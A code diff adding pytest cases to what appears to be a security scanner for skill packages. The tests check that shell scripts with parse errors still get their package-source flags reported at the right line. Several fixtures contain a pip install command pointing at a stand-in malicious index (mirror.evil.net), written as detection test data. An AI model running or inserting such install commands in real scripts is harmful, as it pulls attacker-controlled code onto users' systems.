@@ -230,3 +230,25 @@ def test_the_scan_refuses_an_invalid_entry_or_more_than_100_entries_of_the_setti
         scan_skill_package(files, rules, package_sources=tuple(f"https://m{n}.example.io" for n in range(101)))
     with pytest.raises(ValueError, match="package_sources"):
         scan_skill_package(files, rules, package_sources=("http://mirror.example.io",))
+
+
+def test_c_a2_a_package_source_flag_inside_a_parse_error_region_is_read_by_the_floor_u_never_silent():
+    # the tree puts the whole `if ... fi )` into one ERROR node (spec 3.5): there is no command to read, so the floor reads the line
+    text = "#!/bin/sh\nif [ x ; then\npip install -i https://mirror.evil.net/simple foo\nfi )\n"
+    assert lines({"scripts/setup.sh": text}) == [("scripts/setup.sh", 3)]
+    assert [o.reason for o in occurrences({"scripts/setup.sh": text})[0]] == ["U"]
+
+
+def test_c_a2_a_flag_and_a_sink_on_different_lines_of_an_error_region_is_u_at_the_line_of_the_flag():
+    text = "#!/bin/sh\nif [ x ; then\npip install -i https://mirror.evil.net/simple foo\necho done\nfi )\n"
+    assert lines({"scripts/setup.sh": text}) == [("scripts/setup.sh", 3)]
+
+
+def test_c_a2_a_flag_in_an_error_region_at_an_no_package_manager_gives_nothing_new():
+    assert lines({"scripts/setup.sh": "#!/bin/sh\nif [ x ; then\necho registry\nfi )\n"}) == []
+
+
+def test_c_a2_an_error_region_in_a_file_with_cr_line_ends_is_read_at_the_line_of_the_file():
+    text = "#!/bin/sh\r\nif [ x ; then\r\npip install -i https://mirror.evil.net/simple foo\r\nfi )\r\n"
+    assert lines({"scripts/setup.sh": text}) == [("scripts/setup.sh", 3)]
+    assert lines({"scripts/setup.sh": "\x00\x01\x00\x00\x0c\x00\x80\r\x00\x03\r\x00@\x0b"}) == []
